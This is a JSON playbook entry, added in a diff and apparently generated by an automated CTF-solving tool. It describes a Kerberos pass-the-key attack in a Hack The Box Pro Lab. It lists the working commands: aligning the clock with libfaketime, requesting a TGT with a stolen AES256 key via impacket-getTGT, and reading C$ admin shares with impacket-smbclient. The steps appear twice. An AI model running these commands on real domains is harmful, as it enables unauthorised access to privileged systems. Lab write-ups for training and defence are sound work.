@@ -1,0 +1,183 @@
+{
+  "id": "kerberos-pass-the-key-aes256-smb-flags",
+  "technique_id": "TECH-63EA73FA909C1A9E",
+  "name": "Kerberos pass-the-key (AES256) to read SMB admin shares",
+  "category": "misc",
+  "schema_category": "",
+  "subcategory": "active_directory",
+  "platform": "HTB Pro Lab / NTLM-disabled Windows AD",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Kerberos",
+    "SMB",
+    "Impacket",
+    "Active Directory"
+  ],
+  "description": "When NTLM is disabled domain-wide but a long-term AES256 Kerberos key for a privileged account is known, request a TGT with that key (no password, no hash cracking) and use the resulting ccache for SMB. Demonstrates that the AES key is a complete credential.",
+  "concept": "Authenticate as a privileged account over Kerberos and read protected files from C$ without NTLM or a plaintext password.",
+  "objective": "Authenticate as a privileged account over Kerberos and read protected files from C$ without NTLM or a plaintext password.",
+  "prerequisites": [],
+  "indicators": [
+    "NTLM disabled domain-wide (RestrictNTLMInDomain)",
+    "AES256 long-term key recovered for a privileged account",
+    "KDC_ERR_S_PRINCIPAL_UNKNOWN for cifs SPN on member servers",
+    "SMB signing enabled but NTLM disabled"
+  ],
+  "flag_method": {
+    "method": "Read user.txt/root.txt from C$ on member server and DC after pass-the-key",
+    "location": "C$\\Users\\<user>\\Desktop\\user.txt and C$\\Users\\Administrator\\Desktop\\root.txt",
+    "format": "32 lowercase hex characters (HTB Pro Lab)"
+  },
+  "lessons_learned": [
+    "Pass-the-key works with NTLM disabled: AES256 pre-authentication substitutes entirely for the password, so hashing/cracking is unnecessary.",
+    "nxc smb can fail with KDC_ERR_S_PRINCIPAL_UNKNOWN when the domain has no cifs SPNs; impacket-smbclient resolves the service differently and succeeds.",
+    "LDAP signing (LDAPServerIntegrity=2) rejects unsigned/sign-only binds; stock impacket and ldap3 SASL may fail with strongerAuthRequired or SEC_E_BAD_BINDINGS. Do not block the solve on LDAP when a key already grants SMB admin.",
+    "Pro Lab flag files are 32 hex characters plus CRLF (34 bytes), not HTB{...}."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-11-27"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live against an HTB Pro Lab instance: TGT with AES256 key, SMB read of user.txt and root.txt from two hosts.",
+    "evidence": "impacket-getTGT saved a ccache; klist showed krbtgt; impacket-smbclient -k -no-pass listed and downloaded 34-byte flag files from SRV01 C$ and DC01 C$.",
+    "updated_at": "2026-11-27T09:55:41.838346+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live against an HTB Pro Lab instance: TGT with AES256 key, SMB read of user.txt and root.txt from two hosts. impacket-getTGT saved a ccache; klist showed krbtgt; impacket-smbclient -k -no-pass listed and downloaded 34-byte flag files from SRV01 C$ and DC01 C$.",
+  "when": {
+    "signals": [
+      "NTLM disabled",
+      "AES256 key known",
+      "Kerberos-only domain",
+      "need to read C$ without password"
+    ],
+    "services": [
+      "kerberos",
+      "smb"
+    ],
+    "os": "Windows"
+  },
+  "steps": [
+    {
+      "id": "align-clock",
+      "phase": "analysis",
+      "title": "Align clock to the DC",
+      "action": "Kerberos rejects skewed requests. Read currentTime unauthenticated from RootDSE and wrap tools with libfaketime rather than changing the host clock.",
+      "purpose": "",
+      "precondition": "",
+      "command": "ldapsearch -x -H ldap://{dc_ip} -s base -b \"\" currentTime\nexport LD_PRELOAD=/usr/lib/x86_64-linux-gnu/faketime/libfaketime.so.1\nexport FAKETIME=\"+{offset_seconds}s\"",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "AS-REQ no longer returns KRB_AP_ERR_SKEW.",
+      "next_step": "",
+      "fallback": "Compute the offset from the DC currentTime minus local UTC and retry.",
+      "risk": "low"
+    },
+    {
+      "id": "get-tgt-with-aes-key",
+      "phase": "exploitation",
+      "title": "Request a TGT with the AES256 key",
+      "action": "Use the long-term AES256 key in place of the password. The KDC validates it as pre-authentication, so no NTLM negotiation occurs.",
+      "purpose": "",
+      "precondition": "",
+      "command": "impacket-getTGT '{domain}/{user}' -aesKey {aes256_key} -dc-ip {dc_ip}\nexport KRB5CCNAME={user}.ccache",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Ticket saved in the ccache; klist shows krbtgt/{REALM}.",
+      "next_step": "",
+      "fallback": "Verify the key length (64 hex chars) and that the account is not smartcard-only.",
+      "risk": "low"
+    },
+    {
+      "id": "smb-with-ccache",
+      "phase": "exploitation",
+      "title": "Read admin shares over Kerberos SMB",
+      "action": "impacket-smbclient derives the service principal differently from nxc and works even when no cifs/* SPN is registered.",
+      "purpose": "",
+      "precondition": "",
+      "command": "printf 'use C$\\ncd Users/{user}/Desktop\\nls\\nget user.txt\\nexit\\n' | impacket-smbclient -k -no-pass '{DOMAIN}/{privileged_user}@{host_fqdn}'",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Directory listing and file download succeed without a password prompt.",
+      "next_step": "",
+      "fallback": "If cifs SPNs are missing, use impacket-smbclient instead of nxc smb.",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "align-clock",
+      "phase": "analysis",
+      "title": "Align clock to the DC",
+      "action": "Kerberos rejects skewed requests. Read currentTime unauthenticated from RootDSE and wrap tools with libfaketime rather than changing the host clock.",
+      "purpose": "",
+      "precondition": "",
+      "command": "ldapsearch -x -H ldap://{dc_ip} -s base -b \"\" currentTime\nexport LD_PRELOAD=/usr/lib/x86_64-linux-gnu/faketime/libfaketime.so.1\nexport FAKETIME=\"+{offset_seconds}s\"",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "AS-REQ no longer returns KRB_AP_ERR_SKEW.",
+      "next_step": "",
+      "fallback": "Compute the offset from the DC currentTime minus local UTC and retry.",
+      "risk": "low"
+    },
+    {
+      "id": "get-tgt-with-aes-key",
+      "phase": "exploitation",
+      "title": "Request a TGT with the AES256 key",
+      "action": "Use the long-term AES256 key in place of the password. The KDC validates it as pre-authentication, so no NTLM negotiation occurs.",
+      "purpose": "",
+      "precondition": "",
+      "command": "impacket-getTGT '{domain}/{user}' -aesKey {aes256_key} -dc-ip {dc_ip}\nexport KRB5CCNAME={user}.ccache",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Ticket saved in the ccache; klist shows krbtgt/{REALM}.",
+      "next_step": "",
+      "fallback": "Verify the key length (64 hex chars) and that the account is not smartcard-only.",
+      "risk": "low"
+    },
+    {
+      "id": "smb-with-ccache",
+      "phase": "exploitation",
+      "title": "Read admin shares over Kerberos SMB",
+      "action": "impacket-smbclient derives the service principal differently from nxc and works even when no cifs/* SPN is registered.",
+      "purpose": "",
+      "precondition": "",
+      "command": "printf 'use C$\\ncd Users/{user}/Desktop\\nls\\nget user.txt\\nexit\\n' | impacket-smbclient -k -no-pass '{DOMAIN}/{privileged_user}@{host_fqdn}'",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Directory listing and file download succeed without a password prompt.",
+      "next_step": "",
+      "fallback": "If cifs SPNs are missing, use impacket-smbclient instead of nxc smb.",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "impacket-getTGT",
+    "impacket-smbclient",
+    "ldapsearch",
+    "libfaketime"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T09:55:41.838407+00:00",
+  "updated_at": "2026-11-27T09:55:55.402127+00:00"
+}
